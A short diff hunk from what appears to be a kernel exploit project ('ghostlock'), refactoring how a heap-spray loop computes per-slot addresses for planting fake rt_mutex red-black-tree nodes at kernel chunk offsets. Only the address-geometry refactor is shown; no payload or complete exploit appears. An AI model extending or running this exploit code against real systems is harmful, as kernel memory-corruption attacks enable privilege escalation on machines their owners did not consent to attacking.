@@ -474,8 +474,13 @@ namespace ghostlock::support {
             }
             for (uint32_t slot = 0; slot < attack::kSprayLockSlotRotation;
                  slot++) {
-                const uintptr_t slot_va = attack::spray_lock_slot(base, slot);
-                const uintptr_t node_va = attack::rt_mutex_node_va(base, slot);
+                /* pass7.4 (DIAGNOSIS19 §4): one geometry authority per slot -
+                 * the header rb_root stamp and the node plant target both come
+                 * from attack::slot_geometry, so they cannot diverge. */
+                const attack::SlotGeometry geo =
+                        attack::slot_geometry(base, slot);
+                const uintptr_t slot_va = geo.slot_va;
+                const uintptr_t node_va = geo.node_va;
                 const uintptr_t slot_off = slot_va - base;
                 const uintptr_t node_off = node_va - base;
                 /* buffer offset that lands at kernel chunk offset K is
